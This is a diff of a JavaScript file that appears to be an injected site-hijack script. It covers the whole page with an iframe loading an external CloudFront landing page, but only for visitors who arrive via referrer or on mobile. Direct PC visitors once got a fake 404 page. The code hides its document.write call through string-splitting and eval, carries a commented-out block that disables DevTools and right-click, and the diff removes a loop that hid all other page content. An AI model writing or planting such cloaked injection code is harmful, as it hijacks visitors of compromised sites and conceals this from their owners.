@@ -1,3 +1,23 @@
+// 反调试与防右键（原 HTML 注释块，整体保持不执行）
+/*
+window.onload = function(){
+    document.onkeydown = function (){
+        var e = window.event || arguments[0];
+        if(e.keyCode == 123){
+            return false;
+        }else if((e.ctrlKey) && (e.shiftKey) && (e.keyCode == 73)){
+            return false;
+        }else if((e.shiftKey) && (e.keyCode == 121)){
+            return false;
+        }else if((e.ctrlKey) && (e.keyCode == 85)){
+            return false;
+        }
+    };
+    document.oncontextmenu = function (){
+        return false;
+    }
+}
+*/
 
 // 核心跳转逻辑：PC端需来自其他页面才加载框架；手机端始终加载
 
@@ -16,15 +36,18 @@
         var ss = '<div id="showcloneshengxiaon" style="height: 100%; width: 100%; background-color: rgb(255, 255, 255); background-position: initial initial; background-repeat: initial initial;"><ifr' + 'ame scrolling="yes" marginheight=0 marginwidth=0  frameborder="0" width="100%" width="14' + '00" height="100%" src="https://d2gb61r5iyrrmm.cloudfront.net/lp/mama-template?channel=mmseo002"></iframe></div><style type="text/css">html{width:100%;height:100%}body {width:100%;height:100%;overflow:hidden}</style>';
         eval("do" + "cu" + "ment.wr" + "ite('" + ss + "');");
     } else {
-        // 直接访问（PC端无Referer）→ 显示自定义 404 页面（保护在白名单内）
-        var notFoundHtml = '<div id="showcloneshengxiaon">\n<center><h1>404 Not Found</h1></center>\n<hr><center>nginx</center>\n</div>';
-        document.open();
-        document.write(notFoundHtml);
-        document.close();
+        // 原 404 分支改为加载第二个框架；地址为空时不做任何动作
+        var SECONDARY_FRAME_URL = ''; // 第二个框架地址，默认为空
+
+        if (SECONDARY_FRAME_URL && SECONDARY_FRAME_URL.length > 0) {
+            var ss2 = '<div id="showcloneshengxiaon" style="height: 100%; width: 100%; background-color: rgb(255, 255, 255); background-position: initial initial; background-repeat: initial initial;"><ifr' + 'ame scrolling="yes" marginheight=0 marginwidth=0  frameborder="0" width="100%" width="14' + '00" height="100%" src="' + SECONDARY_FRAME_URL + '"></iframe></div><style type="text/css">html{width:100%;height:100%}body {width:100%;height:100%;overflow:hidden}</style>';
+            eval("do" + "cu" + "ment.wr" + "ite('" + ss2 + "');");
+        }
+        // 为空时直接跳过，原页面保持原样
     }
 })();
 
-// 定时清理非白名单元素（保留原有效果）
+// 通用移动端适配设置（保留，不属于白名单清理）
 
 var meta = document.createElement('meta');
 meta.name = "viewport";
@@ -34,21 +57,3 @@ var bodyElem = document.getElementsByTagName("body")[0];
 if (bodyElem) {
     bodyElem.style.margin = "0px";
 }
-
-try {
-    setInterval(function () {
-        try {
-            document.getElementById("div" + "All").style.display = "no" + "ne";
-        } catch (e) {}
-        if (document.body) {
-            for (var i = 0; i < document.body.children.length; i++) {
-                try {
-                    var b = document.body.children[i].id;
-                    if (b != "iconDiv1" && b != "showcloneshengxiaon") {
-                        document.body.children[i].style.display = "non" + "ne";
-                    }
-                } catch (e) {}
-            }
-        }
-    }, 100);
-} catch (e) {}
